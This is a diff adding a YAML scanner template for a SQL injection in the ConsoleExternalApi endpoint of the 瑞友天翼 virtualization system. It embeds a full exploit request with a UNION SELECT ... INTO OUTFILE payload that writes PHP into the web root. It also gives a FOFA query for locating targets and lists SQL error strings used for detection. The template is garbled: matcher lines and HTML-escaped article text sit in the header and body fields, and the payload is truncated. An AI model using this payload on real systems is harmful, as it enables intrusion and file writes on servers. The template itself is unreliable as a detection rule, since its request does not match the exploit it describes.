@@ -1,0 +1,142 @@
+Id:
+VulnIde: 'vuln-Tss-5166'
+Name: '瑞友天翼虚拟化系统consoleexternalapi-sql注入'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/{{filename}}.xgi'
+    Headers: |-
+      User-Agent: Mozilla/5.0
+      matchers-condition: and
+      matchers: 
+    PostData: |-
+      - type: dsl
+      dsl:
+      - 'status_code_2==200 && contains(body_2, "24ac7a1d67b5ee9e7334d3d5e146b41c") && contains(header_2, "text/html")'
+      %3C/pre%3E
+      %3Ch3%3E修复建议%3C/h3%3E
+      %3Cp%3E1、请联系厂商进行修复。%3Cbr%3E
+      2、如非必要，禁止公网访问该系统。%3Cbr%3E
+      3、设置白名单访问。%3C/p%3E
+      %3Cblockquote%3E
+      %3Cp%3E原文: %3Ca href="https://www.yuque.com/lemonlove7/wiki/wp9beg4sp9186or3"%3Ehttps://www.yuque.com/lemonlove7/wiki/wp9beg4sp9186or3%3C/a%3E%3C/p%3E
+      %3C/blockquote%3E
+      # 瑞友天翼虚拟化系统consoleexternalapi-sql注入
+      ### 漏洞描述
+      瑞友天翼 虚拟化系统 consoleexternalapi sql注入，黑客可以利用该漏洞执行任意SQL语句，如查询数据、下载数据、写入webshell、执行系统命令以及绕过登录限制等。
+      ### 漏洞复现
+      1、fofa
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】瑞友天翼虚拟化系统consoleexternalapi-sql注入
+  
+  【复现要点（语料节选）】
+  %3Ch1%3E瑞友天翼虚拟化系统consoleexternalapi-sql注入%3C/h1%3E
+  %3Ch3%3E漏洞描述%3C/h3%3E
+  %3Cp%3E瑞友天翼 虚拟化系统 consoleexternalapi sql注入，黑客可以利用该漏洞执行任意SQL语句，如查询数据、下载数据、写入webshell、执行系统命令以及绕过登录限制等。%3C/p%3E
+  %3Ch3%3E漏洞复现%3C/h3%3E
+  %3Cp%3E1、fofa%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Etitle="瑞友天翼－应用虚拟化系统"
+  %3C/pre%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718529163867650.png" alt="image"%3E%3Cbr%3E
+  2、部分界面如下%3Cbr%3E
+  %3Cimg src="/ueditor/php/upload/image/20240616/1718529163626978.png" alt="image"%3E%3Cbr%3E
+  3、隐患url，验证如下%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /ConsoleExternalApi.XGI?initParams=command_createUser__pwd_1&key=inner&sign=9252fae35ff226ec26c4d1d9566ebbde HTTP/1.1
+  Host: 
+  Accept-Encoding: gzip
+  Connection: close
+  Content-Length: 588
+  Content-Type: application/json
+  Cookie: PHPSESSID=t50ep2hj6cj7cvoitlrp7noop7; CookieLanguageName=ZH-CN; think_language=zh-CN; UserAuthtype=0
+  User-Agent: Mozilla/5.0
+  {
+  "account": "1' union select '<?php echo(md5(\"dBa9d\"));unlink(__FILE__);?>',NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL into outfile '..\\\\..\\\\WebRoot\\\\{{fi
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-7415）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=107415
+  https://www.yuque.com/lemonlove7/wiki/wp9beg4sp9186or3
+  https://www.yuque.com/lemonlove7/wiki/wp9beg4sp9186or3%3C/a%3E%3C/p%3E
+  https://poc.xsssql.com/ueditor/php/upload/image/20240616/1718529163867650.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 瑞友天翼虚拟化系统consoleexternalapi-sql注入
+    Description: |
+      【语料描述】瑞友天翼虚拟化系统consoleexternalapi-sql注入
+      
+      【复现要点（语料节选）】
+      %3Ch1%3E瑞友天翼虚拟化系统consoleexternalapi-sql注入%3C/h1%3E
+      %3Ch3%3E漏洞描述%3C/h3%3E
+      %3Cp%3E瑞友天翼 虚拟化系统 consoleexternalapi sql注入，黑客可以利用该漏洞执行任意SQL语句，如查询数据、下载数据、写入webshell、执行系统命令以及绕过登录限制等。%3C/p%3E
+      %3Ch3%3E漏洞复现%3C/h3%3E
+      %3Cp%3E1、fofa%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Etitle="瑞友天翼－应用虚拟化系统"
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718529163867650.png" alt="image"%3E%3Cbr%3E
+      2、部分界面如下%3Cbr%3E
+      %3Cimg src="/ueditor/php/upload/image/20240616/1718529163626978.png" alt="image"%3E%3Cbr%3E
+      3、隐患url，验证如下%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /ConsoleExternalApi.XGI?initParams=command_createUser__pwd_1&key=inner&sign=9252fae35ff226ec26c4d1d9566ebbde HTTP/1.1
+      Host: 
+      Accept-Encoding: gzip
+      Connection: close
+      Content-Length: 588
+      Content-Type: application/json
+      Cookie: PHPSESSID=t50ep2hj6cj7cvoitlrp7noop7; CookieLanguageName=ZH-CN; think_language=zh-CN; UserAuthtype=0
+      User-Agent: Mozilla/5.0
+      {
+      "account": "1' union select '<?php echo(md5(\"dBa9d\"));unlink(__FILE__);?>',NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL into outfile '..\\\\..\\\\WebRoot\\\\{{fi
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-7415）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-7415)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-7415). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
